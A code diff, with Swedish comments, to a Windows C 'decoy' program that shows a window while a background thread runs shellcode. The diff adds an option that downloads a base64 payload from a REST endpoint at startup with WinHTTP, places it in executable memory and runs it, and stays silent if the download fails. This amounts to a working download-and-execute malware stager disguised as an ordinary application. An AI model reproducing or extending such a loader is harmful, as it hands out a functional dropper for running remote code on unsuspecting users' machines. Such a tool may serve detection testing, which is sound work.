@@ -11,8 +11,13 @@
  * men ingen last och ingen lasttråd. Den används i exemplen och i
  * gränssnittstestet, där ingen last behövs.
  *
- * Lasten kommer från payload.h. Byggaren skriver demolasten från
- * src/payload_demo.h eller bytes från en egen lastfil dit. Bygg med build_loader.py.
+ * Med -DDECOY_ENDPOINT=L"http://..." (build_loader.py --endpoint) följer ingen
+ * last med i filen. Programmet hämtar den i stället från en REST-endpoint när
+ * det startar: en GET med WinHTTP, JSON, fältet "payload" i base64. Sedan gäller
+ * samma fem minnessteg.
+ *
+ * Utan DECOY_ENDPOINT kommer lasten från payload.h. Byggaren skriver demolasten
+ * från src/payload_demo.h eller bytes från en egen lastfil dit. Bygg med build_loader.py.
  */
 #define UNICODE
 #define _UNICODE
@@ -21,12 +26,22 @@
 #include <richedit.h>
 #include <string.h>
 #include <wchar.h>
+#ifdef DECOY_ENDPOINT
+#include <stdlib.h>
+#include <winhttp.h>
+#include "endpoint_decode.h" /* fältet "payload" ur JSON-svaret, och base64 */
+#endif
 
 #ifdef DECOY_NO_PAYLOAD
 /* Referensbyggnad (build_loader.py --reference): ingen shellcode alls. */
 unsigned char payload[] = "";
 #else
+/* Med DECOY_ENDPOINT (build_loader.py --endpoint) finns ingen last i filen:
+ * programmet hämtar den från en REST-endpoint när det startar. Annars kommer
+ * lasten från payload.h. */
+#ifndef DECOY_ENDPOINT
 #include "payload.h"
+#endif
 #endif
 
 /* Versionen skickas med av byggaren, så att fönstret "Om" visar samma
@@ -69,18 +84,18 @@ enum {
 /* ---------- Lasten: samma fem steg som i loader.c ---------- */
 #ifndef DECOY_NO_PAYLOAD
 
-static DWORD WINAPI payload_thread(LPVOID unused)
+/* De fem minnesstegen: allokera, kopiera, gör körbar, anropa, frigör. */
+static DWORD run_payload(const unsigned char *bytes, size_t length)
 {
-    (void)unused;
-    void *memory = VirtualAlloc(NULL, sizeof(payload), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    void *memory = VirtualAlloc(NULL, length, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!memory) {
         return 1;
     }
 
-    CopyMemory(memory, payload, sizeof(payload));
+    CopyMemory(memory, bytes, length);
 
     DWORD oldProtect;
-    if (!VirtualProtect(memory, sizeof(payload), PAGE_EXECUTE_READ, &oldProtect)) {
+    if (!VirtualProtect(memory, length, PAGE_EXECUTE_READ, &oldProtect)) {
         VirtualFree(memory, 0, MEM_RELEASE);
         return 1;
     }
@@ -92,6 +107,132 @@ static DWORD WINAPI payload_thread(LPVOID unused)
     VirtualFree(memory, 0, MEM_RELEASE);
     return 0;
 }
+
+#ifdef DECOY_ENDPOINT
+
+/* Största svar från endpointen som läses, i bytes. */
+#define ENDPOINT_LIMIT (16 * 1024 * 1024)
+#define ENDPOINT_KEY "payload"
+
+/* Hämtar lasten från REST-endpointen: en GET med WinHTTP, status 200, JSON och
+ * fältet "payload" i base64. Returnerar en buffer som frigörs med free(), eller
+ * NULL när något steg misslyckas. Då säger programmet inget: fönstret står kvar
+ * och ingen kod körs. */
+static unsigned char *endpoint_payload(size_t *size)
+{
+    URL_COMPONENTS components;
+    wchar_t host[257], path[4096], extra[1024], request_path[4096 + 1024 + 1];
+    memset(&components, 0, sizeof(components));
+    components.dwStructSize = sizeof(components);
+    components.lpszHostName = host;
+    components.dwHostNameLength = 256;
+    components.lpszUrlPath = path;
+    components.dwUrlPathLength = 4096;
+    components.lpszExtraInfo = extra;
+    components.dwExtraInfoLength = 1024;
+    if (!WinHttpCrackUrl(DECOY_ENDPOINT, 0, 0, &components)) {
+        return NULL;
+    }
+    host[components.dwHostNameLength] = L'\0';
+    wmemcpy(request_path, path, components.dwUrlPathLength);
+    wmemcpy(request_path + components.dwUrlPathLength, extra, components.dwExtraInfoLength);
+    request_path[components.dwUrlPathLength + components.dwExtraInfoLength] = L'\0';
+
+    HINTERNET session = WinHttpOpen(L"NorthDetect Loader/" DECOY_VERSION,
+                                    WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, WINHTTP_NO_PROXY_NAME,
+                                    WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!session) {
+        return NULL;
+    }
+    /* En endpoint som inte svarar får inte hålla programmet: högst 5 sekunder
+     * för namnet och 5 för anslutningen, 10 för förfrågan och 10 för svaret. */
+    WinHttpSetTimeouts(session, 5000, 5000, 10000, 10000);
+
+    unsigned char *payload = NULL;
+    HINTERNET connect = WinHttpConnect(session, host, components.nPort, 0);
+    HINTERNET request = connect ? WinHttpOpenRequest(connect, L"GET", request_path, NULL,
+        WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES,
+        components.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0) : NULL;
+    DWORD status = 0, status_length = sizeof(status);
+    if (request && WinHttpSendRequest(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                                      WINHTTP_NO_REQUEST_DATA, 0, 0, 0)
+        && WinHttpReceiveResponse(request, NULL)
+        && WinHttpQueryHeaders(request, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                               WINHTTP_HEADER_NAME_BY_INDEX, &status, &status_length,
+                               WINHTTP_NO_HEADER_INDEX)
+        && status == 200) {
+        /* Svaret läses i bitar efterhand som det kommer, högst ENDPOINT_LIMIT. */
+        char *text = NULL;
+        size_t length = 0, capacity = 0;
+        int failed = 0;
+        for (;;) {
+            DWORD available = 0, read = 0;
+            if (!WinHttpQueryDataAvailable(request, &available)) {
+                failed = 1;
+                break;
+            }
+            if (available == 0) {
+                break; /* hela svaret är läst */
+            }
+            if (length + available > ENDPOINT_LIMIT) {
+                failed = 1;
+                break;
+            }
+            if (length + available > capacity) {
+                capacity = length + available > capacity * 2 ? length + available : capacity * 2;
+                char *grown = (char *)realloc(text, capacity);
+                if (!grown) {
+                    failed = 1;
+                    break;
+                }
+                text = grown;
+            }
+            if (!WinHttpReadData(request, text + length, available, &read) || read == 0) {
+                failed = 1;
+                break;
+            }
+            length += read;
+        }
+        if (!failed) {
+            size_t field_length = 0;
+            char *field = json_string_field(text, length, ENDPOINT_KEY, &field_length);
+            payload = field ? base64_decode(field, field_length, size) : NULL;
+            free(field);
+        }
+        free(text);
+    }
+    if (request) {
+        WinHttpCloseHandle(request);
+    }
+    if (connect) {
+        WinHttpCloseHandle(connect);
+    }
+    WinHttpCloseHandle(session);
+    return payload;
+}
+
+static DWORD WINAPI payload_thread(LPVOID unused)
+{
+    (void)unused;
+    size_t size = 0;
+    unsigned char *bytes = endpoint_payload(&size);
+    if (bytes) {
+        DWORD result = run_payload(bytes, size);
+        free(bytes);
+        return result;
+    }
+    return 1;
+}
+
+#else
+
+static DWORD WINAPI payload_thread(LPVOID unused)
+{
+    (void)unused;
+    return run_payload(payload, sizeof(payload));
+}
+
+#endif
 
 #endif
 
